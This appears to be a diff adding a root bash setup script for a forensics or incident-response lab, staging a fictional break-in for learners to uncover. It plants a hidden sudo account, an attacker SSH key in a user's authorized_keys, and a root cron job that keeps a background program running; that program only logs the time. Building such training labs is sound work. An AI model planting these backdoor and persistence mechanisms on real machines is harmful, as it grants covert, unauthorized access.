@@ -1,0 +1,17 @@
+#!/bin/bash
+# This program belongs to the lab: it leaves this machine as it was on the morning of Thursday 18 November.
+# The program that it starts is harmless: it only writes the hour in a file.
+set -e
+[ "$(id -u)" = 0 ] || { echo "Only root, in the tab root@target."; exit 1; }
+if [ -e /run/lab/later ]; then echo "It is already Thursday 18 November 2027."; exit 0; fi
+read -r _ ghost task nest prog _ < /run/lab/case; K=/run/lab/keys
+home() { install -d -m 700 -o "$1" -g "$1" "/home/$1/.ssh"; install -m 600 -o "$1" -g "$1" "$K/$2.pub" "/home/$1/.ssh/authorized_keys"; }
+useradd -m -s /bin/bash pablo; home pablo pablo
+useradd -m -s /bin/bash -G sudo "$ghost"; echo "$ghost:$(od -An -N8 -tx1 /dev/urandom | tr -d ' ')" | chpasswd; home "$ghost" ghost
+cat $K/evil.pub >> /home/hugo/.ssh/authorized_keys
+mkdir -p "$nest"
+printf '#!/bin/bash\n# Harmless, made for a lesson: it only writes the hour in a file.\nwhile true; do date > %s/out; sleep 10; done\n' "$nest" > "$nest/$prog"; chmod 755 "$nest/$prog"
+echo "*/10 * * * * root flock -n $nest/lock $nest/$prog" > "/etc/cron.d/$task"; chmod 644 "/etc/cron.d/$task"
+setsid flock -n "$nest/lock" "$nest/$prog" > /dev/null 2>&1 < /dev/null &
+touch /run/lab/later
+echo "Three weeks have passed. It is Thursday 18 November 2027, and this machine has had visitors."
